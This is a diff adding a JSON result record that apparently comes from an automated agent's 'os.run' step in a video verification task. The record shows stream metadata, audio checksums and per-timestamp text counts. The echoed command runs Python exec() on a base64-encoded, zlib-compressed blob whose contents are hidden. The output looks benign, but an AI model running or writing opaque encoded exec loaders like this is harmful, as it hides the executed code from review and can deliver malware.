@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261202-ig-dgx-sync-v3-verify-003",
+  "replyTo": "task-20261202-ig-dgx-sync-v3-verify-003",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-02T11:20:31.352065+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNqNUtuK2zAQffdX+E02yI6dOBe8uBC2LWzZbl9SKJQSFFmKBbEkRnKyoeTfO8qFLtuF7suZi2ZGc46kemvAx27YWDBcOEcZADvSjrlupzaRbMh9Pfqi9OCyr6JVbMRAaJapbdZunzN31DzbTzKpNNvlva3IHX9fB98Jps8dETR/r89h0MlPIiXGG0EoyfYIAsBACFxnDmuhPSjhMHYeBOsbblrB1/5oBT2o1ne0E2rbedoOwLwyOnQaidgKyYadb/ShKQmVvyhn1g8g1mbwdvDNCgZBvXi+eOmdBaV9ArnzLVagAWWTNI1wTty308SmdRSDwBE6foNDb8X2HwqKUIumZxajomYhxxG4scfghz1xdnDJ/xZ8tVh02Zcsv398+Lb+/PC0fCQ07CnTG5fr2f3jp+XT5Yxf+WyYbhNP8enPpJr38nH4EHh/4tMLORk4AOuFq0NdeW5AUpJwMLYpi0VR/+5ONeLxRB1nO9GM5yE3GlUnKg30zDdb/IQ3NYAd9qoVBl2rrKjLt3W5qfHiRfqkjHFgvImVjiFWyPJDOS/SKCR9SCZlXtAqn9IF2nKMMJ4hTEJ6Ms8XtCpCwTSv6LTAsmmVz4I+VzVXP1aEenrVrqxmYUiBiv4BulgQoA==')).decode())\ncodec_type=video\nwidth=1080\nheight=1920\nduration=55.800000\ncodec_type=audio\nduration=55.819002\nAUDIO_FINAL MD5=47be3c14402a7fd6e4293df92d6df459\nAUDIO_CLEAN MD5=47be3c14402a7fd6e4293df92d6df459\nTXT 1.0 483\nTXT 4.5 0\nTXT 8.0 868\nTXT 12.0 622\nTXT 26.0 10\nTXT 31.0 7\nTXT 37.8 908\nTXT 40.0 2\nTXT 45.4 204\nTXT 50.5 447\nTXT 54.6 2\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261202-145031.log",
+    "duration_ms": 6562,
+    "success": true
+  }
+}
